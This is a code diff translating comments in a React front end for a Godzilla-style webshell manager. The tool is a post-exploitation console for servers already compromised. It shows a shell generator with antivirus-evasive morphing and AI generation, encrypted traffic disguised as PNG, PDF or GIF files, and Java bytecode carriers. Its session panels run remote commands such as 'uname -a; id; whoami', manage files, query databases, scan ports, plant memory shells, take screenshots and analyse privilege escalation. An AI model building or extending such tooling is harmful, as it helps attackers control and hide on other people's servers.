@@ -1,14 +1,14 @@
 "use client";
 
-// webshell-console.tsx — 哥斯拉（Godzilla）风格 Webshell 管理器 UI：
-//   主窗：工具栏（Add/Edit/Delete/Test All/Generate）+ Target表格（复选 | URL | Password |
-//         Encoder | Script | Notes | Status），双击rows打开会话窗
-//   会话窗（深色伪窗口）：标题栏（Target/Connected参数/Disconnected）+ 哥斯拉式功能按钮条
-//         （信息 文件 命令 Database 网络 进程 Memory Shell Servlet Jar Screenshot PHP Tools Notes，
-//         按Payload动态显示）+ 面板区
-//   File Manager器：工具栏（Refresh/Upload/Download/New File/New File夹/Rename/Delete）+
-//         路径栏 + 表格（Name/Modified/Size）
-//   Command Execution：黑底输出区 + 命令rows + cwd，快捷命令按钮
+// webshell-console.tsx — Godzilla-style webshell manager UI:
+//   Main window: toolbar (Add/Edit/Delete/Test All/Generate) + target table (checkbox | URL | Password |
+//         Encoder | Script | Notes | Status); double-click a row to open its session window
+//   Session window (dark pseudo-window): title bar (target / connected parameters / disconnected) + a Godzilla-style action bar
+//         (Info, Files, Command, Database, Network, Process, Memory Shell, Servlet, Jar, Screenshot, PHP Tools, Notes,
+//         shown dynamically per payload) + panel area
+//   File manager: toolbar (Refresh/Upload/Download/New File/New Folder/Rename/Delete) +
+//         path bar + table (Name/Modified/Size)
+//   Command execution: black output area + command rows + cwd, plus shortcut command buttons
 import React from "react";
 import { copyText } from "@/lib/utils";
 import { Card, CardContent } from "@/components/ui/card";
@@ -25,9 +25,9 @@ import {
 
 const SCRIPT_TYPES = ["php", "jsp", "jspx", "asp", "aspx", "py", "node"];
 const ENCODERS = ["raw", "aes", "xor"];
-// Payload投递方式：Script=把源码交给Target端解释器；java=只发字节码，由 JSP 载体 defineClass（仅 jsp/jspx）
+// Payload delivery: Script = hand the source to the target interpreter; java = send bytecode only, loaded by the JSP carrier via defineClass (jsp/jspx only)
 const CARRIERS = [{ v: "", label: "Script" }, { v: "java", label: "Java payload" }];
-// 响应体伪装链：密文套进合法图片/文档外壳，流量侧看不到裸密文
+// Response-body disguise chain: the ciphertext is wrapped in a legitimate image/document shell so bare ciphertext never shows on the wire
 const DISGUISES = [{ v: "", label: "Disguise: Auto" }, { v: "png", label: "Disguise: PNG" }, { v: "pdf", label: "Disguise: PDF" }, { v: "gif", label: "Disguise: GIF" }];
 const isJavaCarrier = (t?: { carrier?: string }) => t?.carrier === "java";
 
@@ -37,7 +37,7 @@ function extOps(st: string): string[] {
   return [];
 }
 
-// ==================== 主窗 ====================
+// ==================== Main window ====================
 
 export default function WebshellConsole() {
   const [targets, setTargets] = React.useState<WSTarget[]>([]);
@@ -104,7 +104,7 @@ export default function WebshellConsole() {
 
   return (
     <div className="space-y-2">
-      {/* 工具栏（哥斯拉主窗顶部） */}
+      {/* Toolbar (top of the Godzilla main window) */}
       <div className="flex flex-wrap items-center gap-2 rounded border bg-muted/30 p-2">
         <Button size="sm" variant="secondary" onClick={() => openEdit()}><PlusIcon className="mr-1 size-4" /> Add</Button>
         <Button size="sm" variant="outline" disabled={!sel.length} onClick={() => openEdit(sel[0])}><PencilIcon className="mr-1 size-4" /> Edit</Button>
@@ -116,7 +116,7 @@ export default function WebshellConsole() {
         <Input className="ml-auto h-8 w-52 text-xs" placeholder="Search URL/name/notes…" value={q} onChange={(e) => onSearch(e.target.value)} />
       </div>
 
-      {/* Target表格（哥斯拉式：复选|URL|Password|Encoder|Script|Notes|Status；双击开窗） */}
+      {/* Target table (Godzilla style: checkbox|URL|Password|Encoder|Script|Notes|Status; double-click opens) */}
       <div className="overflow-hidden rounded border">
         <table className="w-full text-xs">
           <thead className="bg-muted">
@@ -165,7 +165,7 @@ export default function WebshellConsole() {
       </div>
       <div className="text-[10px] text-muted-foreground">Double-click a row to open a session; select rows to edit, delete, or test connectivity.</div>
 
-      {/* Edit/Add对话框 */}
+      {/* Edit/Add dialog */}
       {edit && (
         <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/50" onClick={() => setEdit(null)}>
           <Card className="w-[460px]" onClick={(e) => e.stopPropagation()}>
@@ -189,7 +189,7 @@ export default function WebshellConsole() {
                   value={edit.carrier || ""}
                   onChange={(e) => {
                     const carrier = e.target.value;
-                    // Java 载体只认 jsp/jspx，切过去时顺手纠正Script类型，避免存下一个跑不起来的组合
+                    // The Java carrier only accepts jsp/jspx, so fix the script type on switch — otherwise an unrunnable combination gets saved
                     const st = carrier === "java" && !["jsp", "jspx"].includes(edit.script_type || "")
                       ? "jsp" : edit.script_type;
                     setEdit({ ...edit, carrier, script_type: st });
@@ -222,7 +222,7 @@ export default function WebshellConsole() {
   );
 }
 
-// ==================== Generate对话框 ====================
+// ==================== Generate dialog ====================
 
 function GenerateDialog({ onClose }: { onClose: () => void }) {
   const [st, setSt] = React.useState("php");
@@ -282,7 +282,7 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
                 const v = e.target.value;
                 setCarrier(v);
                 if (v === "java") {
-                  // 载体没有Script文本可混淆，AI Generate与免杀变形都不适用
+                  // A carrier has no script text to obfuscate, so AI Generate and AV-evasive morphing do not apply
                   if (!["jsp", "jspx"].includes(st)) setSt("jsp");
                   setAiMode(false);
                   setEvasiveLevel(0);
@@ -345,14 +345,15 @@ function GenerateDialog({ onClose }: { onClose: () => void }) {
   );
 }
 
-// ==================== 会话窗口（哥斯拉式：深色伪窗口 + 功能按钮条） ====================
+// ==================== Session window (Godzilla style: dark pseudo-window + action bar) ====================
 
 type PanelKey = "info" | "files" | "cmd" | "db" | "net" | "proc" | "memshell" | "servlet" | "jar" | "shot" | "zip" | "phptool" | "note";
 
 function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => void }) {
-  // Java 载体支持 exec/info/File Manager；Database、网络、进程、Memory Shell、Servlet 枚举、
-  // Jar 加载、Remote Screen、压缩/解压这几项在Payload里用 JDK 自带 API 重写过等价实现
-  // （不依赖Target端解释器），所以也能开。仍属Script carrier专属的：PHP 工具。
+  // The Java carrier supports exec/info/file manager; Database, network, process, Memory Shell, servlet enumeration,
+  // Jar loading, remote screen and compress/extract all have equivalent implementations rewritten in the payload
+  // against the JDK's own APIs (no dependency on the target interpreter), so they open too. PHP tools remain
+  // script-carrier only.
   const javaCarrier = isJavaCarrier(target);
   const ops = javaCarrier ? ["db", "net", "proc", "memshell", "servlet", "jar", "shot", "zip"] : extOps(target.script_type);
   const panels: { key: PanelKey; label: string; icon: React.ReactNode }[] = [
@@ -375,7 +376,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
   return (
     <div className="fixed inset-0 z-50 flex items-center justify-center bg-black/70 p-4">
       <div className="flex h-full w-full max-w-[1280px] flex-col overflow-hidden rounded-lg border border-zinc-700 bg-zinc-900 text-zinc-200 shadow-2xl">
-        {/* 标题栏 */}
+        {/* Title bar */}
         <div className="flex items-center gap-2 border-b border-zinc-700 bg-zinc-800 px-3 py-2 text-sm">
           <span className="flex gap-1.5">
             <span className="size-3 rounded-full bg-red-500" /><span className="size-3 rounded-full bg-yellow-500" /><span className="size-3 rounded-full bg-green-500" />
@@ -387,7 +388,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
           </span>
           <button className="ml-auto text-zinc-400 hover:text-red-400" onClick={onClose} title="Disconnect session"><XIcon className="size-4" /></button>
         </div>
-        {/* 功能按钮条（哥斯拉会话顶栏） */}
+        {/* Action bar (Godzilla session top bar) */}
         <div className="flex flex-wrap gap-1 border-b border-zinc-700 bg-zinc-800/60 px-2 py-1.5">
           {panels.map((p) => (
             <button
@@ -399,7 +400,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
             </button>
           ))}
         </div>
-        {/* 面板区 */}
+        {/* Panel area */}
         <div className="min-h-0 flex-1 overflow-auto bg-zinc-900 p-3">
           {panel === "info" && <InfoPanel target={target} />}
           {panel === "files" && <FilesPanel target={target} />}
@@ -420,7 +421,7 @@ function SessionWindow({ target, onClose }: { target: WSTarget; onClose: () => v
   );
 }
 
-// ---------- 深色面板共通小件 ----------
+// ---------- Shared dark-panel primitives ----------
 
 const DInput = (props: React.InputHTMLAttributes<HTMLInputElement>) => (
   <input {...props} className={`rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-xs text-zinc-200 placeholder:text-zinc-500 outline-none focus:border-blue-500 ${props.className || ""}`} />
@@ -432,11 +433,11 @@ const DPre = ({ children }: { children: React.ReactNode }) => (
   <pre className="overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black/60 p-2 font-mono text-[11px] leading-relaxed text-zinc-300">{children}</pre>
 );
 
-// ---------- Run钩子 ----------
+// ---------- Run hook ----------
 
 function useRunner(target: WSTarget) {
   const [busy, setBusy] = React.useState(false);
-  // 1949：列表不再回显Password——Run走 target_id，服务端自取Connected参数。
+  // 1949: the list no longer echoes the password — Run goes by target_id and the server reads the stored connection parameters.
   const base = { target_id: target.id };
   const exec = async (op: string, extra: Record<string, unknown>) => {
     setBusy(true);
@@ -470,7 +471,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
     const r = await exec("exec", { cmd: target.script_type === "php" ? phpCmd : "uname -a; id; whoami" });
     setInfo(r.ok ? r.output : "[Failed] " + r.error);
   };
-  // Privilege escalation analysis：后端跑一组只读查询并结构化，返回纯文本视图直接展示
+  // Privilege escalation analysis: the backend runs a set of read-only queries, structures them, and returns plain text for direct display
   const privesc = async () => {
     setBusy2(true);
     try {
@@ -487,7 +488,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
       <div className="grid grid-cols-2 gap-1 text-xs md:grid-cols-3">
         {[["URL", target.url], ["Payload", `${target.script_type}/${target.encoder}`], ["Alive", target.alive ? "Yes" : "Untested/No"], ["Last checked", target.last_check || "-"], ["Group", target.group], ["Extra headers", target.headers || "-"]].map(([k, v]) => (
           <div key={k} className="rounded border border-zinc-700 bg-zinc-800/60 p-1.5">
-            <span className="text-zinc-500">{k}：</span>
+            <span className="text-zinc-500">{k}:</span>
             <span className="break-all font-mono text-zinc-200">{v}</span>
           </div>
         ))}
@@ -501,7 +502,7 @@ function InfoPanel({ target }: { target: WSTarget }) {
   );
 }
 
-// ---------- Command Execution（哥斯拉：输出区+命令rows） ----------
+// ---------- Command execution (Godzilla: output area + command rows) ----------
 
 function CmdPanel({ target }: { target: WSTarget }) {
   const [out, setOut] = React.useState("");
@@ -566,7 +567,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
   );
 }
 
-// ---------- File Manager（哥斯拉：工具栏+路径栏+表格） ----------
+// ---------- File manager (Godzilla: toolbar + path bar + table) ----------
 
 interface FileRow { name: string; size: number; is_dir: boolean; mtime: number }
 
@@ -593,7 +594,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
       setCwd(nc);
       setPathInput(nc);
     } catch {
-      setErr("Failed to parse directory：" + r.output.slice(0, 200));
+      setErr("Failed to parse directory: " + r.output.slice(0, 200));
     }
   };
 
@@ -674,7 +675,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
 
   return (
     <div className="flex h-full flex-col gap-2">
-      {/* 工具栏（哥斯拉File Manager器） */}
+      {/* Toolbar (Godzilla file manager) */}
       <div className="flex flex-wrap items-center gap-1">
         <DBtn onClick={() => ls(cwd)} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> Refresh</DBtn>
         <DBtn onClick={upload}><FolderUpIcon className="size-3.5" /> Upload</DBtn>
@@ -688,7 +689,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
         <DInput className="min-w-0 flex-1" value={pathInput} onChange={(e) => setPathInput(e.target.value)} onKeyDown={(e) => { if (e.key === "Enter") ls(pathInput); }} placeholder="Path (press Enter to navigate)" />
       </div>
       {err && <div className="rounded border border-red-800 bg-red-950/50 p-1.5 text-xs text-red-400">{err}</div>}
-      {/* 表格 */}
+      {/* Table */}
       <div className="min-h-0 flex-1 overflow-auto rounded border border-zinc-700">
         <table className="w-full text-xs">
           <thead className="sticky top-0 bg-zinc-800">
@@ -754,7 +755,7 @@ function DBPanel({ target }: { target: WSTarget }) {
       if (!j.ok) { setErr(j.error || "SQL failed"); setResult(null); return; }
       setResult({ columns: j.columns || [], rows: j.rows || [], affected: j.affected });
     } catch {
-      setErr("Parse failed：" + r.output.slice(0, 300));
+      setErr("Parse failed: " + r.output.slice(0, 300));
     }
   };
   const probe = async () => {
@@ -823,11 +824,11 @@ function NetPanel({ target }: { target: WSTarget }) {
     if (!r.ok) return setOut("[Failed] " + r.error);
     try {
       const j = JSON.parse(r.output.trim());
-      setOut(`Target ${j.host} open ports：${(j.open || []).join(", ") || "None"}`);
+      setOut(`Target ${j.host} open ports: ${(j.open || []).join(", ") || "None"}`);
     } catch { setOut(r.output); }
   };
   const netstat = async () => {
-    // java 载体直接读 /proc/net/tcp（或 netstat -ano），不需要Target装 netstat
+    // The Java carrier reads /proc/net/tcp directly (or netstat -ano), so the target needs no netstat installed
     if (target.carrier === "java") {
       const r = await ext("net_list", {});
       if (!r.ok) return setOut("[Failed] " + r.error);
@@ -863,8 +864,8 @@ function ProcPanel({ target }: { target: WSTarget }) {
   const { busy, ext, exec } = useRunner(target);
 
   const list = async () => {
-    // php 走 proc_list 插件，java 载体在Payload里重写了同等实现（读 /proc 或 tasklist），
-    // 其余Script语言没有对应插件，退回 ps/tasklist 命令
+    // php goes through the proc_list plugin; the Java carrier rewrote the same thing inside the payload (reading /proc or tasklist),
+    // other script languages have no matching plugin and fall back to ps/tasklist
     if (target.script_type === "php" || target.carrier === "java") {
       const r = await ext("proc_list", {});
       if (!r.ok) return setRaw("[Failed] " + r.error);
@@ -1022,12 +1023,12 @@ function ShotPanel({ target }: { target: WSTarget }) {
   );
 }
 
-// ---------- 压缩 / 解压 ----------
+// ---------- Compress / extract ----------
 
 /**
- * Target路径留空时按惯例推导，省得每次手打：
+ * An empty target path is derived by convention, saving you from typing it every time:
  *   Archive /var/www/html → /var/www/html.zip
- *   Extract /tmp/site.zip → /tmp/site（没有压缩后缀就给 <名>_out，避免解到原包路径上）
+ *   Extract /tmp/site.zip → /tmp/site (no archive suffix → <name>_out, so it never extracts onto the archive itself)
  */
 function deriveDst(op: "zip" | "unzip", src: string): string {
   const clean = src.replace(/[\\/]+$/, "");
@@ -1090,7 +1091,7 @@ function ZipPanel({ target }: { target: WSTarget }) {
   );
 }
 
-// ---------- PHP 工具 ----------
+// ---------- PHP tools ----------
 
 function PHPToolPanel({ target }: { target: WSTarget }) {
   const [out, setOut] = React.useState("");
